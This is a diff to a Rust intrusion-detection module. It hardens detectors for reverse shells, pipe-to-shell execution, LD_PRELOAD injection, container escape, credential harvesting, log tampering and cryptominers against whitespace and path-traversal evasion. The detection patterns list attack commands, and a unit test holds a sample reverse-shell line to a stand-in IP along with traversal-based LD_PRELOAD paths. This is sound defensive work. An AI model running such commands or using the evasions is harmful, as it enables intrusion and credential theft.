@@ -261,7 +261,7 @@ fn is_kernel_thread_masquerade(comm: &str, exe: Option<&str>) -> bool {
     // Bracketed kernel-thread naming convention or exact critical kthread prefixes
     // on a process that actually has a userspace executable path.
     let bracketed_kthread = comm.starts_with('[')
-        && comm.ends_with(']')
+        && (comm.ends_with(']') || comm.len() >= 15)
         && (comm.starts_with("[kworker")
             || comm.starts_with("[ksoftirqd")
             || comm.starts_with("[kthreadd")
@@ -273,7 +273,13 @@ fn is_kernel_thread_masquerade(comm: &str, exe: Option<&str>) -> bool {
     bracketed_kthread || unbracketed_kworker
 }
 
+fn collapse_ws(cmd: &str) -> String {
+    cmd.split_whitespace().collect::<Vec<_>>().join(" ")
+}
+
 fn is_reverse_shell_cmdline(cmd: &str) -> bool {
+    let cmd = collapse_ws(cmd);
+    let cmd = cmd.as_str();
     cmd.contains("/dev/tcp/")
         || cmd.contains("/dev/udp/")
         || (cmd.contains("bash -i") && cmd.contains(">&"))
@@ -293,6 +299,8 @@ fn is_reverse_shell_cmdline(cmd: &str) -> bool {
 }
 
 fn is_staged_pipe_exec(cmd: &str) -> bool {
+    let cmd = collapse_ws(cmd);
+    let cmd = cmd.as_str();
     let piped_to_shell = cmd.contains("| sh")
         || cmd.contains("|sh")
         || cmd.contains("| bash")
@@ -323,15 +331,23 @@ fn is_suspicious_ld_preload(cmd: &str) -> bool {
                 .trim_matches(|c| c == '"' || c == '\'' || c == ';');
             for seg in token.split(':') {
                 let s = seg.trim_matches(|c| c == '"' || c == '\'');
-                if s.starts_with("/tmp/")
-                    || s.starts_with("/dev/shm/")
-                    || s.starts_with("/var/tmp/")
-                    || s.starts_with("/run/shm/")
-                    || s.starts_with("./")
-                    || s.starts_with("../")
-                    || s.starts_with("/memfd:")
-                    || s.starts_with("/dev/fd/")
-                    || s.starts_with("/proc/")
+                // R39-T2-04: Check relative prefixes before lexical canonicalization, then
+                // canonicalize absolute paths so `//tmp/lib.so` or `/usr/../tmp/lib.so` cannot evade.
+                if s.starts_with("./") || s.starts_with("../") || s.starts_with("/memfd:") {
+                    return true;
+                }
+                let canon = if s.starts_with('/') {
+                    crate::detect::canonicalize_lexical_path(s)
+                } else {
+                    s.to_string()
+                };
+                if canon.starts_with("/tmp/")
+                    || canon.starts_with("/dev/shm/")
+                    || canon.starts_with("/var/tmp/")
+                    || canon.starts_with("/run/shm/")
+                    || canon.starts_with("/dev/fd/")
+                    || canon.starts_with("/proc/")
+                    || canon.starts_with("/memfd:")
                 {
                     return true;
                 }
@@ -343,17 +359,23 @@ fn is_suspicious_ld_preload(cmd: &str) -> bool {
 }
 
 fn is_container_escape_cmdline(cmd: &str) -> bool {
-    (cmd.contains("nsenter")
-        && (cmd.contains("--target 1")
-            || cmd.contains("--target=1")
-            || cmd.contains("-t 1")
-            || cmd.contains("-t1")))
-        || cmd.contains("release_agent")
-        || (cmd.contains("chroot /host") && (cmd.contains("sh") || cmd.contains("bash")))
+    // R37-T2-11: Collapse whitespace so multiple spaces or tabs cannot bypass flag matching.
+    let norm: String = cmd.split_whitespace().collect::<Vec<_>>().join(" ");
+    (norm.contains("nsenter")
+        && (norm.contains("--target 1")
+            || norm.contains("--target=1")
+            || norm.contains("-t 1")
+            || norm.contains("-t1")))
+        || norm.contains("release_agent")
+        || (norm.contains("chroot /host") && (norm.contains("sh") || norm.contains("bash")))
 }
 
 fn is_credential_harvest_cmdline(cmd: &str) -> bool {
+    let cmd = collapse_ws(cmd);
+    let cmd = cmd.as_str();
+    // R37-T2-11 / R39-T2-04: Collapse whitespace and include AWS IMDSv2 token endpoint.
     cmd.contains("169.254.169.254/latest/meta-data/iam/security-credentials")
+        || cmd.contains("169.254.169.254/latest/api/token")
         || cmd.contains("metadata.google.internal/computemetadata/v1/instance/service-accounts")
         || ((cmd.contains("cat ") || cmd.contains("grep ") || cmd.contains("awk "))
             && cmd.contains("/etc/shadow"))
@@ -361,6 +383,8 @@ fn is_credential_harvest_cmdline(cmd: &str) -> bool {
 }
 
 fn is_log_tamper_cmdline(cmd: &str) -> bool {
+    let cmd = collapse_ws(cmd);
+    let cmd = cmd.as_str();
     cmd.contains("auditctl -d")
         || cmd.contains("unset histfile")
         || cmd.contains("histsize=0")
@@ -376,6 +400,9 @@ fn is_log_tamper_cmdline(cmd: &str) -> bool {
 }
 
 fn is_cryptominer_cmdline(cmd: &str) -> bool {
+    // R40-T2-02: Collapse whitespace so tabs/newlines cannot evade `-o `.
+    let cmd = collapse_ws(cmd);
+    let cmd = cmd.as_str();
     cmd.contains("stratum+tcp://")
         || cmd.contains("stratum+ssl://")
         || cmd.contains("stratum2+tcp://")
@@ -828,7 +855,7 @@ mod tests {
         let ld = sample_proc(
             "env",
             Some("/usr/bin/env"),
-            Some("LD_PRELOAD=/dev/shm/hook.so /usr/bin/id"),
+            Some("ld_preload=/dev/shm/hook.so /usr/bin/id"),
         );
         assert!(analyze_exec_behavior(&ld, "/usr/bin/env")
             .mitre_techniques()
@@ -939,5 +966,21 @@ mod tests {
         kc.correlate_and_enrich(&mut f_late, &[]);
         assert_eq!(f_late.severity, Severity::Medium);
         assert!(f_late.detail.get("kill_chain").is_none());
+    }
+
+    #[test]
+    fn wave17_r39_t2_04_whitespace_collapse_and_ld_preload_canonicalization() {
+        assert!(
+            is_reverse_shell_cmdline("bash   -i   >&   /dev/tcp/1.2.3.4/4444"),
+            "multi-space reverse shell cmdline must be detected"
+        );
+        assert!(
+            is_suspicious_ld_preload("ld_preload=//tmp/evil.so /bin/true"),
+            "double-slash //tmp/evil.so LD_PRELOAD must be detected"
+        );
+        assert!(
+            is_suspicious_ld_preload("ld_preload=/usr/lib/../../tmp/evil.so /bin/true"),
+            "traversal /usr/lib/../../tmp/evil.so LD_PRELOAD must be detected"
+        );
     }
 }
